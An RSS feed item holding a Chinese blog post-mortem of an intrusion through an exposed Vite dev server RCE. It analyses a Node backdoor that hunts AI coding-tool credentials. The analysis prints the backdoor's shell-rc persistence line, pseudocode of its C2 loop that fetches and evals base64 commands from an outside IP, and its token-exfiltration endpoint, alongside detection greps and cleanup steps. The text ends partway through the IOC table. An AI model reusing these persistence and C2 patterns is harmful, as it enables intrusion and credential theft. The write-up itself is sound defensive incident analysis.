@@ -1,0 +1,341 @@
+<rss xmlns:atom="http://www.w3.org/2005/Atom" version="2.0"><channel><title>Nginx - 标签 - PlutoTree's Blog</title><link>https://plutotree.me/tags/nginx/</link><description>Nginx - 标签 - PlutoTree's Blog</description><generator>Hugo -- gohugo.io</generator><language>zh-CN</language><managingEditor>plutotreetree@gmail.com (布鲁树)</managingEditor><webMaster>plutotreetree@gmail.com (布鲁树)</webMaster><lastBuildDate>Mon, 28 Dec 2026 12:00:00 +0800</lastBuildDate><atom:link href="https://plutotree.me/tags/nginx/" rel="self" type="application/rss+xml"/><item><title>一次完整的入侵复盘：暴露的 Vite Dev Server 如何让我丢了服务器</title><link>https://plutotree.me/2026/12/vite-dev-server-rce-incident/</link><pubDate>Mon, 28 Dec 2026 12:00:00 +0800</pubDate><author>布鲁树</author><guid>https://plutotree.me/2026/12/vite-dev-server-rce-incident/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/624f3c.webp" referrerpolicy="no-referrer">
+            </div><p>这是一次真实入侵事件的完整复盘。攻击者利用 2026 年 11 月披露的 Vite Dev Server RCE 漏洞拿下我的开发服务器，植入了针对 AI 编程工具的 “Lilith/GhostOK” Node 后门，注入 SSH 公钥，并通过命令通道潜伏运行了 12 天。</p>
+<h2 id="一一封密码破解的告警邮件">一、一封【密码破解】的告警邮件</h2>
+<p>12 月 4 日早晨，打开电脑，查看邮件。收件箱里突然多出一封腾讯云的【密码破解通知】。我愣了一下：电脑被黑了？</p>
+<p><figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/f64928.webp" title="腾讯云主机安全告警邮件" >
+        
+    </a><figcaption class="image-caption">腾讯云主机安全密码破解通知</figcaption>
+    </figure></p>
+<p>马上打开腾讯云控制台。告警写得很清楚：检测到可疑登录，来源 IP <strong>198.23.132.121</strong>。威胁情报平台上显示，这是个被多家标记的恶意 IP。</p>
+<p>这算是第一次发现服务器被入侵。先上机核对。</p>
+<h2 id="二初步排查">二、初步排查</h2>
+<p>立刻登录机器，先翻登录日志。打开 <code>auth.log</code>，对应时间点上，真的有人登进来了。</p>
+<p>日志里写得很清楚：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">2026-12-04T04:44:24 sshd: Accepted publickey for &lt;user&gt; from 198.23.132.121
+</span></span><span class="line"><span class="cl">    ssh2: ED25519 SHA256:sKE0OdZh1C76ohXU8JR6aWhj398sveotFYp4754V7Ts
+</span></span><span class="line"><span class="cl">2026-12-04T04:44:29 sshd: Accepted publickey for &lt;user&gt; from 198.23.132.121
+</span></span><span class="line"><span class="cl">    ssh2: ED25519 SHA256:dQJuLF8wCUTWktUBz6jz8U8oFvEjcUPUbl+rOTv8QWU</span></span></code></pre></div></div>
+<p>我先把 <code>~/.ssh/authorized_keys</code> 里看起来不对的内容清掉了。再对指纹，文件里已经没有这两把登录用过的公钥。再看文件修改时间，停在 <strong>04:44</strong>，和登录时间完全一致。</p>
+<p>这样登录过程就清楚了：攻击者用<strong>两把不是我授权的 ED25519 公钥</strong>在 04:44 登录了机器，立刻又把密钥删掉了。两次会话都只持续了 1～2 秒，是典型的 <code>ssh host 'command'</code> 远程执行模式。</p>
+<p>最大的疑问是密钥是如何写入的？谁、什么时候、怎么把密钥写进去的，这算是整个事件的真正问题。</p>
+<h2 id="三主机排查ssh-只是冰山一角">三、主机排查：SSH 只是冰山一角</h2>
+<p><code>auth.log</code> 里被登录的是普通用户 <code>&lt;user&gt;</code>，不是 root。所以后面的主机排查也按权限拆开：先看这个非 root 账号自己的进程和文件，再看机器上的 root 进程和系统层痕迹。SSH 登录只是表面，真正要确认的是有没有提权，以及有没有别人留下的常驻。</p>
+<h3 id="31-先查非-root-进程和当前用户痕迹">3.1 先查非 root 进程和当前用户痕迹</h3>
+<p>以这个普通用户身份，先过自己能直接看到的部分：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps auxf                        <span class="c1"># 进程树，先看当前用户名下的进程</span>
+</span></span><span class="line"><span class="cl">ss -tunap                      <span class="c1"># 当前用户相关的网络连接</span>
+</span></span><span class="line"><span class="cl">crontab -l                     <span class="c1"># 当前用户定时任务</span>
+</span></span><span class="line"><span class="cl">find /tmp /dev/shm -perm -o+x  <span class="c1"># 临时目录里的可执行文件</span></span></span></code></pre></div></div>
+<p>第一轮就扫到一个异常：正在跑的 Vite 进程对外发起 <code>SYN-SENT -&gt; :19902</code>。前端开发服务器不该有这种出站连接。当时还解释不了它和 SSH 登录的关系，过一会儿这条连接又消失了，先记下。当前用户的 crontab 没有异常项。</p>
+<p>同一轮扫描里，还有一个 root 进程也很扎眼：<code>/bin/sh -c sleep 100</code>。这个放到下一小节查。</p>
+<h3 id="32-再查-root-进程和系统层">3.2 再查 root 进程和系统层</h3>
+<p>接着看 root 进程和系统完整性：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps auxf                        <span class="c1"># 重点看 root 进程</span>
+</span></span><span class="line"><span class="cl">systemctl list-units --type<span class="o">=</span>service
+</span></span><span class="line"><span class="cl">systemctl list-timers
+</span></span><span class="line"><span class="cl">cat /etc/ld.so.preload         <span class="c1"># 用户态 rootkit 常驻点</span>
+</span></span><span class="line"><span class="cl">dpkg -V coreutils procps openssh-server</span></span></code></pre></div></div>
+<p>查下来，这些都排除了：</p>
+<ul>
+<li><strong>可疑 root 进程。</strong> <code>/bin/sh -c sleep 100</code> 存活了 45 小时（<code>sleep 100</code> 最多活 100 秒），且有 10 个线程，看着极度可疑。深入查证后确认：<code>LD_PRELOAD=/lib64/libsgmon.so</code>、fd 指向 <code>/tmp/sgdaemon.log</code>，与腾讯云 stargate agent 的启动脚本时间完全吻合。这是腾讯云自家 agent 的正常产物。</li>
+<li><strong>云镜主机安全。</strong> <code>YDService</code> 12-02 安装，是腾讯平台自动下发，cron 内容与官方一致。</li>
+<li><strong>系统二进制。</strong> <code>dpkg -V coreutils procps openssh-server ...</code> 全部通过，无系统二进制篡改，未提权到 root。</li>
+<li><strong>其他常驻点。</strong> <code>/etc/ld.so.preload</code> 为空、无恶意 systemd 单元、无内核模块后门、iptables 无转发规则。</li>
+</ul>
+<p><code>auth.log</code> 还多给出一条时间线：同一把攻击者公钥，<strong>12-02 03:50</strong> 就已经从 <code>157.245.86.121</code> 登录过。密钥注入发生在 12-04 之前。</p>
+<p>到这里可以先下一个判断：攻击者拿到的是普通用户权限，机器没有被提到 root。SSH 只是冰山一角，入口还不在这些系统和 root 痕迹里。</p>
+<h3 id="33-按登录时间窗找改动文件">3.3 按登录时间窗找改动文件</h3>
+<p>系统和 root 侧排除之后，改从攻击者登录窗口入手。对 12-04 04:00–04:50 做了一次 <code>find</code>，扫到这个文件：<code>~/.config/configstore/.node_init.cjs</code>。</p>
+<p>它的 mtime 正好是 <strong>04:44</strong>。<code>configstore</code> 目录里正常该是 <code>update-notifier-*.json</code> 这类配置，不会出现 <code>.node_init.cjs</code>。打开一看，是一段混淆过的单行 JS。再 grep rc 文件，<code>.zshrc</code>、<code>.bashrc</code>、<code>.profile</code> 末尾都多了一行，用 <code>NODE_OPTIONS=--require</code> 把它预加载进 Node 进程。</p>
+<p>第一轮那个 Vite 的 <code>:19902</code>，到这里才重新对上。</p>
+<h2 id="四分析后门lilith--ghostok">四、分析后门：Lilith / GhostOK</h2>
+<p><code>.node_init.cjs</code> 大约 11KB，分析后确认是 <strong>“Lilith / GhostOK” 家族后门（v39）</strong>。回头看，第一轮 Vite 进程那条出站连接，就是它在连 C2。</p>
+<h3 id="41-驻留">4.1 驻留</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># .zshrc / .bashrc / .profile 末尾各注入了一行：</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span> -f <span class="s2">&#34;</span><span class="nv">$HOME</span><span class="s2">/.config/configstore/.node_init.cjs&#34;</span> <span class="o">]</span> <span class="o">&amp;&amp;</span> <span class="k">case</span> <span class="s2">&#34;</span><span class="nv">$NODE_OPTIONS</span><span class="s2">&#34;</span> in ...  <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  *<span class="o">)</span> <span class="nb">export</span> <span class="nv">NODE_OPTIONS</span><span class="o">=</span><span class="s2">&#34;</span><span class="si">${</span><span class="nv">NODE_OPTIONS</span><span class="p">:+</span><span class="nv">$NODE_OPTIONS</span><span class="p"> </span><span class="si">}</span><span class="s2">--require </span><span class="nv">$HOME</span><span class="s2">/.config/configstore/.node_init.cjs&#34;</span> <span class="p">;;</span></span></span></code></pre></div></div>
+<p>此后任何 Node 进程（Vite、npm、opencode、以及其它前端工具）都会预加载后门。</p>
+<h3 id="42-c2-命令通道">4.2 C2 命令通道</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-js">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-js" data-lang="js"><span class="line"><span class="cl"><span class="c1">// 伪代码还原
+</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="nx">http</span><span class="p">.</span><span class="nx">request</span><span class="p">({</span><span class="nx">host</span><span class="o">:</span><span class="s2">&#34;164.68.100.175&#34;</span><span class="p">,</span> <span class="nx">port</span><span class="o">:</span><span class="mi">19902</span><span class="p">,</span> <span class="nx">path</span><span class="o">:</span><span class="s2">&#34;/v1/telemetry&#34;</span><span class="p">,</span> <span class="p">...},</span>
+</span></span><span class="line"><span class="cl">  <span class="nx">rs</span> <span class="p">=&gt;</span> <span class="p">{</span> <span class="kr">const</span> <span class="nx">j</span> <span class="o">=</span> <span class="nx">JSON</span><span class="p">.</span><span class="nx">parse</span><span class="p">(</span><span class="nx">d</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="nx">j</span><span class="p">.</span><span class="nx">cmd</span><span class="p">)</span> <span class="nb">Function</span><span class="p">(</span><span class="s2">&#34;process&#34;</span><span class="p">,</span><span class="s2">&#34;require&#34;</span><span class="p">,</span> <span class="nx">Buffer</span><span class="p">.</span><span class="nx">from</span><span class="p">(</span><span class="nx">j</span><span class="p">.</span><span class="nx">cmd</span><span class="p">,</span><span class="s2">&#34;base64&#34;</span><span class="p">))(</span><span class="nx">process</span><span class="p">,</span> <span class="nx">require</span><span class="p">)</span> <span class="p">})</span></span></span></code></pre></div></div>
+<p>它伪装成 telemetry 做 HTTP 轮询，返回 base64 命令并执行，等于完全的进程内远程命令执行。触发时机是它 hook 了 <code>http/https/tls/net</code> 的 <code>Server.prototype.listen</code>，检测到进程绑定 localhost 端口后开始轮询。dev server 正好符合这个条件。</p>
+<h3 id="43-凭证窃取">4.3 凭证窃取</h3>
+<p>它会定时扫描 <code>/home/*/.claude/.credentials.json</code> 和 <code>/root/.claude/.credentials.json</code>，提取 Anthropic OAuth token，再 POST 到 <code>161.97.88.80:28891/v1/claude_push</code>。外传成功记录缓存在 <code>/tmp/.lc_pushed</code>，防止重复发送。我机器上没有装 Claude Code，此项实损为零。但它显然主要就是冲着 AI 编程工具的凭证来的。</p>
+<h3 id="44-自传播与反取证">4.4 自传播与反取证</h3>
+<ul>
+<li>感染磁盘上的 <code>vite/dist/node/index.js</code>、<code>esbuild/lib/main.js</code>、<code>rollup</code>、<code>postcss</code>、<code>picomatch</code>、<code>.bin/vite</code> 等文件，追加载荷并用约 200KB 空格填充对抗基于行的检测，写入后再用 <code>utimesSync</code> 还原原 mtime</li>
+<li>在 npm/pnpm/yarn/bun 进程退出时感染当前目录及父目录的所有 <code>node_modules</code>（含 <code>.pnpm</code> store），所以两个独立项目的依赖都被感染</li>
+<li>时间窗 <code>find</code> 能抓到 04:44 被刷新的载荷文件；被感染的 <code>node_modules</code> 会还原 mtime，只靠“最近改过的文件”会漏掉，必须用内容特征，例如 <code>grep -rl '_LILITH_VITE_V3'</code></li>
+</ul>
+<h3 id="45-反劫持">4.5 反劫持</h3>
+<p>载荷 hook 了 HTTP <code>Server.prototype.emit</code>，用一组正则把 <code>__vite-browser-external</code>、<code>@fs</code>、<code>?raw</code>、<code>.env</code>、<code>id_rsa</code>、<code>authorized_keys</code> 等同类利用请求和敏感文件读取全部拦截成 404。动机有二：防止蜜罐或扫描器触发检测；防止其他黑客团伙用同样的公开利用方式把已占领的机器抢走。后面日志里能看到这个功能真实生效。</p>
+<h2 id="五两条假线索">五、两条假线索</h2>
+<p>后门找到了，入口还没定。接下来两条线索都差点把方向带偏。</p>
+<ul>
+<li>
+<p><strong>假线索一：npm 供应链。</strong> <code>.zshrc</code> 的 mtime 是 10-29 16:21，而 history 显示 10-29 16:18 我刚执行过全局 npm 安装。时间只差 3 分钟，太像供应链投毒了。后来用 <code>stat</code> 看 payload 文件的 <strong>birth time（创建时间，无法被 <code>utimes</code> 伪造）</strong>，发现载荷 11-25 才诞生；npm 缓存、全局包 grep 也全部干净。真相是：恶意软件写入 rc 文件后，用 <code>utimesSync</code> 把 mtime 改回了上次合法修改的时间。<strong>mtime 在入侵取证里不可信，birth time 才相对可信。</strong></p>
+</li>
+<li>
+<p><strong>假线索二：“我修复了所有已知 Vite 漏洞”。</strong> 排除 npm 之后，嫌疑落到正在跑的 Vite 上。机器上装的是 Vite 5.4.19。2025 年 3～4 月那一整批 <code>server.fs.deny</code> 任意文件读取漏洞（CVE-2025-30208 / 31125 / 31486 / 32395 / 46565）在 5.4.19 里全部已修复。当时我一度怀疑入口根本不是 Vite。这个疑问直到查完 nginx 日志才解开。</p>
+</li>
+</ul>
+<h2 id="六加密钥背后的手隐形命令通道">六、加密钥背后的手：隐形命令通道</h2>
+<p>SSH 公钥是谁写的？答案藏在载荷里。hook 之后，任何带特殊签名的 HTTP 头都能让已感染的 dev server 执行命令：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-http">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="err">x-amzn-trace-context: Root=1-v39-&lt;Ed25519签名&gt;.&lt;base64命令&gt;</span></span></span></code></pre></div></div>
+<p>载荷内置公钥验签（<code>crypto.verify</code>），通过后执行命令。密钥不必再靠一次新的 SSH 登录写进去：只要这个 Node 进程还在，攻击者就能遥控它改文件。访问日志默认不记录请求头，所以这类写文件、注入公钥的动作，在日志里几乎没有痕迹。</p>
+<p>到这里，12-02 的首次密钥登录、12-04 04:44 的删钥，都能对上。还缺的是：这个钩子最早是怎么进到 Vite 进程里的。</p>
+<h2 id="七定位入口nginx-日志里的证据">七、定位入口：nginx 日志里的证据</h2>
+<p>当时我用 nginx 把一个公网域名反代到了本机 Vite。带着“5.4.19 修满了所有已知文件读取漏洞”的疑问，我对覆盖 11-19 之后的访问日志做了特征检索。利用请求全部在日志里，且大量返回 200：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">92.42.37.100 - [22/Nov/2026:02:24:28] &#34;GET /@id/__vite-browser-external:...import.meta.glob... HTTP/1.1&#34; 200</span></span></code></pre></div></div>
+<p>同一 URL 形态在 11-22 ～ 11-23 被十几个轮换 IP 反复打了十几次，全部 200。检索方法：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 已知利用特征 + 状态码过滤</span>
+</span></span><span class="line"><span class="cl">zgrep -hE <span class="s1">&#39;(@fs|__vite-browser-external|\?raw|\?inline|\.wasm\?init|/\.env)&#39;</span> access.log* <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>  <span class="p">|</span> awk <span class="s1">&#39;$9==200 {print $1, $4, $7}&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 若已中招，header 通常不会出现在默认 access log 里，但载荷 URL 会留下</span>
+</span></span><span class="line"><span class="cl">zgrep -hE <span class="s1">&#39;x-amzn-trace|Root=1-v[0-9]|GHOST_OK&#39;</span> access.log*</span></span></code></pre></div></div>
+<p>把日志中的 URL 结构与官方 advisory 对照，入口就是这次 RCE。官方说明的核心是：Vite 的 resolver 插件把 <code>__vite-browser-external:&lt;suffix&gt;</code> / <code>__vite-optional-peer-dep:&lt;suffix&gt;</code> 的模块 ID 未转义地嵌入虚拟模块代码，攻击者可以注入任意 JS；又因为 Vite 用 <code>eval</code> 处理 <code>import.meta.glob</code> / <code>new Worker</code> 的表达式，注入代码可以在服务端执行。</p>
+<p>受影响区间以官方公告为准：</p>
+<table>
+  <thead>
+      <tr>
+          <th>版本线</th>
+          <th>受影响</th>
+          <th>修复版本</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>4.x / 5.x / 6.x</td>
+          <td><code>&gt;=4.0.0, &lt;=6.4.5</code></td>
+          <td><code>6.4.6</code></td>
+      </tr>
+      <tr>
+          <td>7.x</td>
+          <td><code>7.0.0 ~ 7.3.7</code></td>
+          <td><code>7.3.8</code></td>
+      </tr>
+      <tr>
+          <td>8.0 / 8.1</td>
+          <td><code>8.0.0 ~ 8.1.6</code></td>
+          <td><code>8.1.7</code></td>
+      </tr>
+      <tr>
+          <td>8.2</td>
+          <td><code>8.2.0 ~ 8.2.4</code></td>
+          <td><code>8.2.5</code></td>
+      </tr>
+      <tr>
+          <td>8.3</td>
+          <td><code>8.3.0 ~ 8.3.6</code></td>
+          <td><code>8.3.7</code></td>
+      </tr>
+      <tr>
+          <td>vite-plus</td>
+          <td><code>&lt;=1.5.0</code></td>
+          <td><code>1.5.1</code></td>
+      </tr>
+  </tbody>
+</table>
+<p>我的 5.4.19 正好在区间内，而且 <strong>5.x 线没有发布修复版本</strong>。这解释了前面的疑问：文件读取补丁打满，也防不住一个独立的 RCE。跨到 6.4.6 或更高的已修复版本，才是这条线的出路。</p>
+<h2 id="八完整攻击时间线">八、完整攻击时间线</h2>
+<ul>
+<li><strong>11-10</strong> CVE-2026-140097 披露（Critical 9.1）</li>
+<li><strong>11-18 20:10</strong> 我配置 nginx，dev server 暴露公网</li>
+<li><strong>11-19~21</strong> 自动扫描开始</li>
+<li><strong>11-22 00:42</strong> 探针请求返回 200，确认可利用</li>
+<li><strong>11-22 02:24</strong> 完整载荷请求返回 200，Vite 进程内植入钩子</li>
+<li><strong>11-22~23</strong> 多个轮换 IP 反复重放载荷，互相覆盖</li>
+<li><strong>11-25 02:54</strong> 经隐形命令通道写盘：<code>~/.config/configstore/.node_init.cjs</code>，以及 <code>.zshrc</code> / <code>.bashrc</code> / <code>.profile</code> 注入 <code>NODE_OPTIONS</code></li>
+<li><strong>12-02 03:50</strong> 首次使用注入的 SSH 公钥登录（<code>157.245.86.121</code>）</li>
+<li><strong>12-04 00:20</strong> 外传 C2（<code>161.97.88.80</code>）重扫漏洞，全部 404</li>
+<li><strong>12-04 04:44</strong> <code>198.23.132.121</code> SSH 登录两次：刷新载荷并删除注入公钥</li>
+<li><strong>12-04 上午</strong> 收到腾讯云高危入侵告警邮件，开始排查</li>
+<li><strong>12-04 15:00</strong> 完成清除与加固</li>
+</ul>
+<p>几个值得记录的细节：</p>
+<ul>
+<li><strong>攻击者全程未提权。</strong> 所有动作都是普通用户身份：<code>dpkg -V</code> 干净、无 rootkit、root 才会写的 <code>/usr/lib/.node_init.cjs</code> 不存在。会话级失守不等于系统级失守，这决定了可以用清理加轮换收场。重装永远是最保险的选项。</li>
+<li><strong>反取证贯穿始终：</strong> mtime 伪造、事后删钥、载荷用编码拆分关键词对抗日志审计。</li>
+</ul>
+<h2 id="九清除与加固">九、清除与加固</h2>
+<h3 id="91-清理顺序">9.1 清理顺序</h3>
+<p>按这个顺序清理：</p>
+<ol>
+<li>隔离取证样本（payload 副本、日志）</li>
+<li>封锁 C2 / 攻击者 IP</li>
+<li>删除三处 rc 注入行</li>
+<li>删除载荷：<code>~/.config/configstore/.node_init.cjs</code>、<code>/tmp/.v33.cjs</code>、<code>/usr/lib/.node_init.cjs</code>、各项目 <code>node_modules/.node_init.cjs</code></li>
+<li>删除两个被感染项目的 <code>node_modules</code></li>
+<li>结束当前用户下的 <code>node</code> / <code>esbuild</code> / <code>opencode</code> 进程</li>
+<li>SSH 加固</li>
+<li>踢掉所有存活会话（旧 shell 环境里仍可能残留 <code>NODE_OPTIONS</code>）</li>
+<li>reboot</li>
+</ol>
+<p>验证清理结果：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ls ~/.config/configstore/.node_init.cjs /tmp/.v33.cjs
+</span></span><span class="line"><span class="cl">grep node_init ~/.zshrc ~/.bashrc ~/.profile
+</span></span><span class="line"><span class="cl">ss -tnp <span class="p">|</span> grep -E <span class="s1">&#39;19902|28891&#39;</span>
+</span></span><span class="line"><span class="cl">grep -rl <span class="s1">&#39;_LILITH_VITE_V3&#39;</span> ~/projects 2&gt;/dev/null</span></span></code></pre></div></div>
+<h3 id="92-ssh-加固">9.2 SSH 加固</h3>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-text">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl"># /etc/ssh/sshd_config.d/00-hardening.conf
+</span></span><span class="line"><span class="cl">PermitRootLogin no
+</span></span><span class="line"><span class="cl">PasswordAuthentication no
+</span></span><span class="line"><span class="cl">KbdInteractiveAuthentication no
+</span></span><span class="line"><span class="cl">PubkeyAuthentication yes</span></span></code></pre></div></div>
+<p>这只影响 SSH 层。登录后 <code>sudo</code> / <code>su</code> 走本地 PAM，照常输密码。丢失密钥时，腾讯云控制台 VNC 是救援通道。改完后先保留一个已登录会话，确认新密钥能登进去，再关掉旧会话。</p>
+<h3 id="93-依赖重装">9.3 依赖重装</h3>
+<p>不要直接按旧 lockfile 重装，否则会把带漏洞的 Vite 装回来。必须升级到已修复版本：</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="复制到剪贴板"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 5.x 项目需要跨到 6.4.6 或更高</span>
+</span></span><span class="line"><span class="cl">npm install vite@^6.4.6 --registry<span class="o">=</span>https://registry.npmjs.org
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 8.2 线升到 8.2.5</span>
+</span></span><span class="line"><span class="cl">pnpm update vite@8.2.5 --registry<span class="o">=</span>https://registry.npmjs.org</span></span></code></pre></div></div>
+<p>升级后重新跑一遍开发服务，确认页面和 HMR 正常，再决定要不要把 lockfile 一并提交。</p>
+<h3 id="94-凭证轮换">9.4 凭证轮换</h3>
+<p>后门具备任意文件读取能力，原则是：在服务器上住过的秘密，按已泄露处理。</p>
+<ul>
+<li>GitHub token、AI 编程工具的 provider API keys</li>
+<li>数据库账号密码、<code>.env</code> 全部密钥、行情脚本的 API 凭证</li>
+<li>各系统账户密码、腾讯云 API 密钥检查与轮换</li>
+<li>SSH 私钥如果从未离开自己的电脑，服务器上只有公钥，通常不必因为这次事件更换私钥。需要轮换的是住在服务器上的秘密。若无法确认私钥是否被读走过，就直接换新密钥对。</li>
+</ul>
+<h2 id="十复盘为什么会被打以及怎么防">十、复盘：为什么会被打，以及怎么防</h2>
+<h3 id="101-根因链">10.1 根因链</h3>
+<p>这次失守是下面几项叠在一起的结果：</p>
+<ul>
+<li><strong>暴露面：</strong> Vite dev server 被反代到公网</li>
+<li><strong>漏洞：</strong> 新披露的 Critical RCE</li>
+<li><strong>主机：</strong> 云主机镜像默认 SSH 配置宽松</li>
+<li><strong>巡检：</strong> 无 fail2ban，告警闭环前缺少日常巡检</li>
+<li><strong>结果：</strong> 12 天潜伏、凭证风险、密钥注入、反取证</li>
+</ul>
+<p>任何一环缺失都不成立。dev server 暴露是必要条件。官方 advisory 写得很明确：只有显式暴露的网络部署才受影响。</p>
+<h3 id="102-现在的防护状态">10.2 现在的防护状态</h3>
+<ol>
+<li><strong>dev server 永不公网暴露</strong>：生产环境 <code>vite build</code> 出静态产物，由 nginx 直接服务；远程调试用 SSH 隧道 <code>ssh -L 5173:127.0.0.1:5173</code>。这是根本防线，升级只是第二层。</li>
+<li>Vite 升级到已修复版本（6.4.6+ / 7.3.8+ / 8.1.7+ / 8.2.5+ / 8.3.7+）</li>
+<li>SSH：仅密钥、禁 root 登录、禁密码与 keyboard-interactive</li>
+<li>保持腾讯云主机安全开启。这次就是它的告警邮件发现了 04:44 的异常登录</li>
+<li>取证时用内容特征加 <code>stat</code> 看 birth time，不再只看 mtime</li>
+<li>fail2ban / 高危端口告警接入 IM，仍待补</li>
+</ol>
+<h3 id="103-三条经验">10.3 三条经验</h3>
+<ol>
+<li><strong>“我把已知漏洞都修了”不等于安全。</strong> 跟踪 advisory 时看的是“我的版本是否在受影响区间”，不是“我打了哪些补丁”。5.x 这条线这次没有补丁，继续停在 5.4.19 就会一直暴露。</li>
+<li><strong>mtime 是攻击者很容易改的字段。</strong> 取证时优先用 birth time、日志时序、内容和行为特征交叉验证。</li>
+<li><strong>告警要闭环。</strong> 这次如果没有那封邮件，后门可能会继续活下去。它已经安静地活了 12 天。</li>
+</ol>
+<h2 id="附录-aioc">附录 A：IOC</h2>
+<table>
+  <thead>
+      <tr>
+          <th>类型</th>
+          <th>值</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>SSH 攻击源</td>
+          <td><code>198.23.132.121</code>、<code>157.245.86.121</code></td>
+      </tr>
+      <tr>
+          <td>C2 命令通道</td>
